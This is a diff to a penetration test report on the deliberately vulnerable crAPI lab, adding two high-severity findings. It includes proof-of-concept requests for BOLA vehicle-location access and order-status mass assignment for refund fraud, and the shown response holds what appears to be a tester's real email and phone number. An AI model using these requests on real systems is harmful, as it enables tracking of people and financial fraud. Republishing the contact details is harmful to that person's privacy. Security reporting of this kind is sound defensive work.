@@ -35,7 +35,7 @@
     </tr>
     <tr>
       <td><strong>Report Status</strong></td>
-      <td>Authenticated API Testing In Progress · 1 Medium &amp; 1 Informational Finding Confirmed</td>
+      <td>Authenticated API Testing In Progress · 2 High, 1 Medium &amp; 1 Informational Findings Confirmed</td>
     </tr>
     <tr>
       <td><strong>Evidence Repository</strong></td>
@@ -62,7 +62,7 @@
 
 A formal grey-box Vulnerability Assessment and Penetration Testing (VAPT) engagement is being conducted against the **Connected-Car Web & REST API Platform (crAPI)**. The objective of this assessment is to evaluate the security posture of the platform's public-facing web gateway, backend microservice routing layer, authentication and authorization controls, and supporting REST API endpoints against industry-recognized threat models.
 
-Initial network discovery, service fingerprinting, and unauthenticated API endpoint enumeration have been completed against the target host, and authenticated API security testing is actively underway. To date, **1 Medium-severity vulnerability** (`CRAPI-001`: Excessive Data Exposure via Community Posts API) and **1 Informational observation** (`INFO-001`: 7-day unrevokable RS256 JWT lifetime) have been confirmed and documented alongside the verified attack surface and baseline controls.
+Initial network discovery, service fingerprinting, and unauthenticated API endpoint enumeration have been completed against the target host, and authenticated API security testing is actively underway. To date, **2 High-severity vulnerabilities** (`CRAPI-002`: Broken Object Level Authorization in Vehicle Location API; `CRAPI-003`: Mass Assignment / Order Status Manipulation in Shop Orders API), **1 Medium-severity vulnerability** (`CRAPI-001`: Excessive Data Exposure via Community Posts API), and **1 Informational observation** (`INFO-001`: 7-day unrevokable RS256 JWT lifetime) have been confirmed and documented alongside the verified attack surface and baseline controls.
 
 ### 1.2 Overall Risk Posture (Summary Matrix)
 
@@ -87,8 +87,8 @@ Initial network discovery, service fingerprinting, and unauthenticated API endpo
     <tr>
       <td><strong>High</strong></td>
       <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
-      <td align="center"><code>0</code></td>
-      <td>Pending Additional Testing</td>
+      <td align="center"><code>2</code></td>
+      <td>Confirmed (<code>CRAPI-002</code>, <code>CRAPI-003</code>)</td>
     </tr>
     <tr>
       <td><strong>Medium</strong></td>
@@ -112,7 +112,7 @@ Initial network discovery, service fingerprinting, and unauthenticated API endpo
   <tfoot>
     <tr>
       <td colspan="2"><strong>Overall Engagement Risk Rating</strong></td>
-      <td colspan="2"><img src="https://img.shields.io/badge/MEDIUM-D97706?style=flat-square" alt="MEDIUM" /> <img src="https://img.shields.io/badge/ASSESSMENT%20IN%20PROGRESS-374151?style=flat-square" alt="ASSESSMENT IN PROGRESS" /></td>
+      <td colspan="2"><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /> <img src="https://img.shields.io/badge/ASSESSMENT%20IN%20PROGRESS-374151?style=flat-square" alt="ASSESSMENT IN PROGRESS" /></td>
     </tr>
   </tfoot>
 </table>
@@ -333,6 +333,22 @@ ffuf -u http://localhost:8888/community/api/FUZZ -w wordlists/api-words.txt -mc 
   </thead>
   <tbody>
     <tr>
+      <td><code>CRAPI-002</code></td>
+      <td><a href="#crapi-002-broken-object-level-authorization-bola--idor-in-vehicle-location-api">Broken Object Level Authorization (BOLA / IDOR) in Vehicle Location API</a></td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><code>API1:2023 / CWE-639</code></td>
+      <td><code>GET /identity/api/v2/vehicle/{vehicleId}/location</code></td>
+      <td>Confirmed</td>
+    </tr>
+    <tr>
+      <td><code>CRAPI-003</code></td>
+      <td><a href="#crapi-003-mass-assignment--order-status-manipulation-in-shop-orders-api">Mass Assignment / Order Status Manipulation in Shop Orders API</a></td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><code>API3:2023 / CWE-915</code></td>
+      <td><code>PUT /workshop/api/shop/orders/{orderId}</code></td>
+      <td>Confirmed</td>
+    </tr>
+    <tr>
       <td><code>CRAPI-001</code></td>
       <td><a href="#crapi-001-excessive-data-exposure-via-community-posts-api">Excessive Data Exposure via Community Posts API</a></td>
       <td><img src="https://img.shields.io/badge/MEDIUM-D97706?style=flat-square" alt="MEDIUM" /></td>
@@ -467,6 +483,175 @@ curl -s -H "Authorization: Bearer <REDACTED_JWT>" http://localhost:8888/communit
 
 <div align="left">
 
+#### `[CRAPI-002]` Broken Object Level Authorization (BOLA / IDOR) in Vehicle Location API
+
+<table>
+  <tbody>
+    <tr>
+      <td><strong>Severity</strong></td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><strong>CVSS v3.1 Score</strong></td>
+      <td><code>7.5 (AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N)</code></td>
+    </tr>
+    <tr>
+      <td><strong>OWASP Mapping</strong></td>
+      <td><code>OWASP API1:2023 — Broken Object Level Authorization</code></td>
+      <td><strong>MITRE CWE</strong></td>
+      <td><code>CWE-639 (Authorization Bypass Through User-Controlled Key)</code></td>
+    </tr>
+    <tr>
+      <td><strong>Affected Component</strong></td>
+      <td><code>crapi-identity</code> (proxied via <code>crapi-web</code>)</td>
+      <td><strong>Affected Endpoint</strong></td>
+      <td><code>GET /identity/api/v2/vehicle/{vehicleId}/location</code></td>
+    </tr>
+  </tbody>
+</table>
+
+</div>
+
+- **Description**: The vehicle location telemetry endpoint verifies only that the caller presents a valid Bearer JWT, without validating whether the authenticated principal owns or is authorized to access the requested `vehicleId` resource. Consequently, any authenticated user can supply an arbitrary vehicle UUID in the path parameter and retrieve another customer's vehicle telemetry and owner profile fields.
+- **Business & Security Impact**: Chained directly with `CRAPI-001` (which leaks peer `vehicleid` UUIDs via the Community Posts API), an authenticated attacker can enumerate and track the real-time GPS coordinates (`latitude: 32.778889`, `longitude: -91.919243`), full names (`Adam`), and email addresses (`adam007@example.com`) of arbitrary vehicle owners, creating severe customer privacy, physical safety, and regulatory exposure.
+- **Steps to Reproduce**:
+  1. Authenticate as a standard customer account and capture a valid Bearer JWT (`$TOKEN`).
+  2. Obtain a target customer's `vehicleid` UUID (`f89b5f21-7829-45cb-a650-299a61090378` belonging to `Adam`) from `GET /community/api/v2/community/posts/recent` (`CRAPI-001`).
+  3. Issue an authenticated `GET` request to `/identity/api/v2/vehicle/f89b5f21-7829-45cb-a650-299a61090378/location` using the attacker's Bearer JWT and observe `HTTP 200 OK` with the victim's GPS location and PII.
+
+<details>
+<summary><strong>Proof of Concept &amp; Evidence:</strong> Authenticated <code>curl</code> Request, JSON Response &amp; Screenshot (<code>finding-02-bola-vehicle-location.png</code>)</summary>
+
+**Authenticated Request:**
+
+```bash
+curl -s -H "Authorization: Bearer <REDACTED_JWT>" http://localhost:8888/identity/api/v2/vehicle/f89b5f21-7829-45cb-a650-299a61090378/location | python3 -m json.tool
+```
+
+**Observed JSON Response:**
+
+```json
+{
+    "carId": "f89b5f21-7829-45cb-a650-299a61090378",
+    "vehicleLocation": {
+        "id": 1,
+        "latitude": "32.778889",
+        "longitude": "-91.919243"
+    },
+    "fullName": "Adam",
+    "email": "adam007@example.com"
+}
+```
+
+<br />
+
+![BOLA / IDOR in Vehicle Location API](../evidence/02-findings/finding-02-bola-vehicle-location.png)
+
+</details>
+
+- **Remediation Recommendation**: Enforce server-side object ownership validation (`vehicle.owner_id == current_user.id`) within the `crapi-identity` handler before querying or returning telemetry data for `{vehicleId}`, returning `HTTP 403 Forbidden` (or `404 Not Found`) on unauthorized access attempts. Additionally, minimize the telemetry response schema so redundant owner PII (`fullName`, `email`) is not returned alongside GPS coordinates.
+
+---
+
+<div align="left">
+
+#### `[CRAPI-003]` Mass Assignment / Order Status Manipulation in Shop Orders API
+
+<table>
+  <tbody>
+    <tr>
+      <td><strong>Severity</strong></td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><strong>CVSS v3.1 Score</strong></td>
+      <td><code>7.1 (AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:L)</code></td>
+    </tr>
+    <tr>
+      <td><strong>OWASP Mapping</strong></td>
+      <td><code>OWASP API3:2023 — Broken Object Property Level Authorization (Mass Assignment)</code></td>
+      <td><strong>MITRE CWE</strong></td>
+      <td><code>CWE-915 (Improperly Controlled Modification of Dynamically-Determined Object Attributes)</code></td>
+    </tr>
+    <tr>
+      <td><strong>Affected Component</strong></td>
+      <td><code>crapi-workshop</code> (proxied via <code>crapi-web</code>)</td>
+      <td><strong>Affected Endpoint</strong></td>
+      <td><code>PUT /workshop/api/shop/orders/{orderId}</code></td>
+    </tr>
+  </tbody>
+</table>
+
+</div>
+
+- **Description**: The shop order update endpoint binds client-supplied JSON properties directly to the underlying order model without enforcing an explicit field allowlist or server-side state-machine validation. By injecting the `"status": "returned"` attribute into a `PUT` request for an existing order (`id: 11`), an authenticated customer can arbitrarily transition the order state to `returned` without undergoing an authorized return verification process.
+- **Business & Security Impact**: Manipulating the order `status` to `"returned"` triggers an automated `$10.00` wallet credit refund—restoring the customer's available balance from `$30` back to `$40`—while the customer retains the purchased item (`Wheel`). Repeated exploitation enables unbounded fraudulent balance restoration, inventory loss, and order accounting integrity corruption.
+- **Steps to Reproduce**:
+  1. Authenticate as a customer and purchase an item from the shop (e.g., `Wheel` at `$10.00`, creating order `id: 11` and reducing the available balance from `$40` to `$30`).
+  2. Replay or modify `PUT /workshop/api/shop/orders/11` in Burp Suite Repeater with a JSON body containing `"product_id": 2`, `"quantity": 1`, and `"status": "returned"`.
+  3. Confirm the server responds with `HTTP/1.1 200 OK` and `"status": "returned"`, then reload `/shop` to observe the available balance restored to `$40`.
+
+<details>
+<summary><strong>Proof of Concept &amp; Evidence:</strong> Burp Suite Repeater Request/Response &amp; Shop Balance Screenshots (<code>finding-03-mass-assignment-burp-request.png</code>, <code>finding-03-mass-assignment-balance-refund.png</code>)</summary>
+
+**HTTP Request (Burp Suite Repeater — JWT redacted):**
+
+```http
+PUT /workshop/api/shop/orders/11 HTTP/1.1
+Host: localhost:8888
+Authorization: Bearer <REDACTED_JWT>
+Content-Type: application/json
+Content-Length: 66
+
+{
+  "product_id":2,
+  "quantity":1,
+  "status":"returned"
+}
+```
+
+**Observed HTTP Response (`200 OK`):**
+
+```http
+HTTP/1.1 200 OK
+Server: openresty/1.27.1.2
+Date: Fri, 27 Nov 2026 13:13:47 GMT
+Content-Type: application/json
+Content-Length: 298
+
+{
+  "orders":{
+    "id":11,
+    "user":{
+      "email":"rahul.bastia00@gmail.com",
+      "number":"6371480952"
+    },
+    "product":{
+      "id":2,
+      "name":"Wheel",
+      "price":"10.00",
+      "image_url":"images/wheel.svg"
+    },
+    "quantity":1,
+    "status":"returned",
+    "transaction_id":"597309e9-baaf-416c-81eb-394bd56c4bb2",
+    "created_on":"2026-11-27T13:10:08.936645"
+  }
+}
+```
+
+<br />
+
+![Burp Suite Repeater Mass Assignment Request](../evidence/02-findings/finding-03-mass-assignment-burp-request.png)
+
+<br />
+
+![Shop UI Available Balance Restored to $40](../evidence/02-findings/finding-03-mass-assignment-balance-refund.png)
+
+</details>
+
+- **Remediation Recommendation**: Restrict user-modifiable properties on `PUT /workshop/api/shop/orders/{orderId}` using strict input schemas/DTOs that explicitly reject server-managed attributes (`status`, `price`, `transaction_id`, `user`). Implement order returns exclusively through a dedicated, server-validated return workflow that enforces role-based authorization, valid state-machine transitions, and idempotent refund accounting.
+
+---
+
+<div align="left">
+
 #### `[INFO-001]` Extended 7-Day Unrevokable RS256 JWT Lifetime
 
 <table>
@@ -584,9 +769,9 @@ Authorization: Bearer <REDACTED_JWT>
       <td><strong>Short-Term</strong></td>
       <td><code>8–30 Days</code></td>
       <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
-      <td><code>None Identified</code></td>
-      <td>Enforce strict ownership validation, property-level allowlists, and token/secret hardening across microservices.</td>
-      <td>Pending Additional Testing</td>
+      <td><code>CRAPI-002</code>, <code>CRAPI-003</code></td>
+      <td>Enforce server-side object ownership checks (<code>vehicle.owner_id == current_user.id</code>) on vehicle telemetry endpoints and strict input DTO allowlisting with server-validated return workflows on shop orders.</td>
+      <td>Open — Remediation Pending</td>
     </tr>
     <tr>
       <td><strong>Medium-Term</strong></td>
@@ -621,6 +806,22 @@ Authorization: Bearer <REDACTED_JWT>
     </tr>
   </thead>
   <tbody>
+    <tr>
+      <td><code>CRAPI-002</code></td>
+      <td>Broken Object Level Authorization (BOLA / IDOR) in Vehicle Location API</td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><code>8–30 Days</code></td>
+      <td>Enforce server-side object ownership validation (<code>vehicle.owner_id == current_user.id</code>) on <code>GET /identity/api/v2/vehicle/{vehicleId}/location</code> before returning telemetry data, and strip redundant owner PII.</td>
+      <td>Open</td>
+    </tr>
+    <tr>
+      <td><code>CRAPI-003</code></td>
+      <td>Mass Assignment / Order Status Manipulation in Shop Orders API</td>
+      <td><img src="https://img.shields.io/badge/HIGH-EA580C?style=flat-square" alt="HIGH" /></td>
+      <td><code>8–30 Days</code></td>
+      <td>Restrict user-modifiable fields on <code>PUT /workshop/api/shop/orders/{orderId}</code> using strict input schemas/DTOs and handle order returns exclusively via a dedicated, server-validated return workflow.</td>
+      <td>Open</td>
+    </tr>
     <tr>
       <td><code>CRAPI-001</code></td>
       <td>Excessive Data Exposure via Community Posts API</td>
